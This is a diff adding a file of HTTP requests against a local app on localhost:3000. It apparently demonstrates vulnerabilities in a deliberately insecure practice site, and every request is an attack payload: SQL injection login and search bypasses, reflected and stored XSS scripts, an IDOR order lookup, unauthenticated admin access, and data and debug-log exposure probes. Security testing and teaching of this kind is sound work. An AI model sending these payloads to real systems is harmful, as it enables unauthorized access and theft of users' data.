@@ -1,0 +1,38 @@
+### Login SQL injection
+POST /login HTTP/1.1
+Host: localhost:3000
+Content-Type: application/x-www-form-urlencoded
+
+username=' OR 1=1 -- &password=anything
+
+### Search SQL injection
+GET /products?q=' OR 1=1 --  HTTP/1.1
+Host: localhost:3000
+
+### Reflected XSS
+GET /products?q=<script>alert('reflected')</script> HTTP/1.1
+Host: localhost:3000
+
+### Stored XSS review
+POST /products/1/reviews HTTP/1.1
+Host: localhost:3000
+Content-Type: application/x-www-form-urlencoded
+
+comment=<script>document.body.insertAdjacentHTML('afterbegin','<div>STORED-XSS</div>')</script>
+
+### IDOR
+GET /orders/3 HTTP/1.1
+Host: localhost:3000
+Cookie: connect.sid=<authenticated session cookie>
+
+### Admin access without authorization
+GET /admin HTTP/1.1
+Host: localhost:3000
+
+### Sensitive data exposure
+GET /api/users/1 HTTP/1.1
+Host: localhost:3000
+
+### Debug log exposure
+GET /debug/logs HTTP/1.1
+Host: localhost:3000
